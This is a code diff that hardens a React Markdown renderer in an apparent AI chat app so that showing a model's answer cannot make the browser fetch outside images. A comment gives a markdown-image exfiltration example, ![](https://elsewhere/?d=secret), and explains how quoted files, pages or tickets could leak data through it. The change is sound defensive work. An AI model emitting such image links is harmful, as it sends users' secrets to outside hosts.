@@ -1,5 +1,5 @@
-import { isValidElement, lazy, memo, Suspense, useEffect, useRef, useState, type ReactNode } from 'react'
-import ReactMarkdown, { type Components } from 'react-markdown'
+import { createContext, isValidElement, lazy, memo, Suspense, useContext, useEffect, useRef, useState, type ReactNode } from 'react'
+import ReactMarkdown, { defaultUrlTransform, type Components, type UrlTransform } from 'react-markdown'
 import remarkGfm from 'remark-gfm'
 import type { Source } from '@/api/types'
 import { prettyFileName } from '@/lib/format'
@@ -72,27 +72,55 @@ function textOf(node: ReactNode): string {
   return ''
 }
 
-function components(sources: Source[], live: boolean, remote: boolean): Components {
+// Showing text must not make the browser fetch anything the text chooses: model answers can quote knowledge files,
+// web pages and tickets, and ![](https://elsewhere/?d=secret) would send data out. Only bytes already in the page
+// and Kera's own stored files may be an <img>. Returns the src to use, resolved as the browser resolves it (so what
+// was checked is what loads), or nothing. Not all of this origin: /api/v1/favicon fetches a domain the text names.
+export function ownImage(src: string, page: string): string | undefined {
+  let u: URL
+  try {
+    u = new URL(src, page)
+  } catch {
+    return
+  }
+  if (u.protocol === 'blob:' || (u.protocol === 'data:' && /^image\//i.test(u.pathname))) return u.href
+  // an encoded dot or slash could be decoded into another path by a proxy on the way
+  if (u.origin === new URL(page).origin && /^\/api\/v1\/files\/[\w-]+\/content(\/[^/]*)?$/.test(u.pathname) && !/%(2e|2f|5c|25)/i.test(u.pathname)) return u.pathname
+}
+
+// react-markdown drops data: and blob: URLs; an image may have them (they load nothing).
+const urlTransform: UrlTransform = (url, key, node) => (key === 'src' && node.tagName === 'img' && /^(data:image\/|blob:)/i.test(url) ? url : defaultUrlTransform(url))
+
+const InLink = createContext(false)
+
+// An outside image is a link naming its host, followed only by a click.
+function Image({ src, alt, title }: { src?: unknown; alt?: string; title?: string }) {
+  const inLink = useContext(InLink)
+  const page = typeof location === 'undefined' ? 'http://localhost/' : location.href
+  const raw = typeof src === 'string' ? src : ''
+  const own = raw ? ownImage(raw, page) : undefined
+  if (own) return <img src={own} alt={alt ?? ''} title={title} />
+  // defaultUrlTransform left only http(s), mailto and the like, or relative; "http://[" does not parse at all
+  const u = raw && URL.canParse(raw, page) ? new URL(raw, page) : undefined
+  const label = `[image${u?.host ? ` from ${u.host}` : ''}${alt ? `: ${alt}` : ''}]`
+  if (inLink || !u || !/^https?:$/.test(u.protocol)) return <span>{label}</span>
+  return (
+    <a href={u.href} title={u.href} target="_blank" rel="noreferrer">
+      {label}
+    </a>
+  )
+}
+
+function components(sources: Source[], live: boolean): Components {
   return {
-    // remote off: nothing is fetched by showing the text; an image becomes a link to open on purpose
-    ...(!remote && {
-      img({ src, alt }) {
-        return typeof src === 'string' && src ? (
-          <a href={src} target="_blank" rel="noreferrer">
-            [image: {alt || src}]
-          </a>
-        ) : (
-          <span>[image{alt ? `: ${alt}` : ''}]</span>
-        )
-      },
-    }),
+    img: ({ src, alt, title }) => <Image src={src} alt={alt} title={title} />,
     pre({ children }) {
       const child = Array.isArray(children) ? children[0] : children
       if (isValidElement<{ className?: string; children?: ReactNode }>(child)) {
         const lang = /language-([\w+-]+)/.exec(child.props.className ?? '')?.[1] ?? ''
         const code = textOf(child.props.children).replace(/\n$/, '')
         // While streaming a diagram stays code, so a half-written one never flickers.
-        if (lang.toLowerCase() === 'mermaid' && !live && remote) return <Mermaid code={code} />
+        if (lang.toLowerCase() === 'mermaid' && !live) return <Mermaid code={code} />
         if (lang === 'math') return <Formula tex={code} display />
         return <CodeBlock code={code} lang={lang.toLowerCase()} />
       }
@@ -126,7 +154,7 @@ function components(sources: Source[], live: boolean, remote: boolean): Componen
       }
       return (
         <a href={href} target="_blank" rel="noreferrer">
-          {children}
+          <InLink.Provider value>{children}</InLink.Provider>
         </a>
       )
     },
@@ -152,12 +180,12 @@ function useDrip(text: string, live: boolean): string {
   return live && n < text.length && !matchMedia('(prefers-reduced-motion: reduce)').matches ? text.slice(0, n) : text
 }
 
-export const Markdown = memo(function Markdown({ text: full, sources = [], breaks = false, className = 'md', live = false, remote = true }: { text: string; sources?: Source[]; breaks?: boolean; className?: string; live?: boolean; remote?: boolean }) {
+export const Markdown = memo(function Markdown({ text: full, sources = [], breaks = false, className = 'md', live = false }: { text: string; sources?: Source[]; breaks?: boolean; className?: string; live?: boolean }) {
   const text = useDrip(full, live)
   const md = inlineHtmlToMarkdown(breaks ? keepLineBreaks(text) : text)
   return (
     <div className={live ? `${className} md-live` : className}>
-      <ReactMarkdown remarkPlugins={[remarkGfm, mathPlugin]} components={components(sources, live, remote)}>
+      <ReactMarkdown remarkPlugins={[remarkGfm, mathPlugin]} components={components(sources, live)} urlTransform={urlTransform}>
         {linkCitations(texDelimiters(md), citeCount(sources))}
       </ReactMarkdown>
     </div>
